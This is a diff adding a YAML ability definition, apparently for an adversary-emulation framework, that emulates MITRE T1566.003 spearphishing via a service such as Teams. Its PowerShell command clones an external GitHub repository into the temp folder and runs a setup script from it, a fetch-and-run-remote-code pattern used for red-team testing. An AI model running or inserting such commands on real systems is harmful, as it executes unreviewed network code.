@@ -1,0 +1,14 @@
+id: req-t1566-003
+name: T1566.003 Spearphishing via Service Setup
+description: Provides a JSON export of a Teams chat demonstrating an external guest delivering malware.
+tactic: initial-access
+technique_id: T1566.003
+technique_name: Phishing
+sub_technique: Spearphishing via Service
+tag: mitre
+executors:
+- name: psh
+  platform: windows
+  command: if(Test-Path "$env:TEMP\IA_Repo"){Remove-Item -Recurse -Force "$env:TEMP\IA_Repo"}; git clone https://github.com/hacktifytechnologies/Initial-Access.git "$env:TEMP\IA_Repo"; & "$env:TEMP\IA_Repo\T1566.003-Spearphishing_via_Service\setup.ps1"
+  payloads: []
+  parsers: []
